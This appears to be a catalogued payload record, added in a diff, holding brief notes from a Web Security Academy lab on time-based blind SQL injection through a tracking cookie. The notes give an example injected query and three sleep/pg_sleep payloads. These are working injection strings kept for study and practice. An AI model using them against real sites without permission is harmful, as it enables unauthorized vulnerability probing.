@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-13/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-13/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-13/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 527845de8ecc509d6026650dbe40af00bff03d2f9a4c77dbf407d2aee5b76867
+ingest_hash: 527845de8ecc509d6026650dbe40af00bff03d2f9a4c77dbf407d2aee5b76867
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #13 - Blind SQL Injection with time delays\n\nVulnerable parameter - tracking cookie\n\nEnd Goal:\n- to prove that the field is vulnerable to blind SQLi (time based)\n\nAnalysis:\n\nselect tracking-id from tracking-table where trackingid='OVmpehhTPt2iCL19'|| (SELECT sleep(10))--';\n\n' || (SELECT sleep(10))-- -x\n' || (SELECT pg_sleep(10))-- \n\nscript.py <url>"
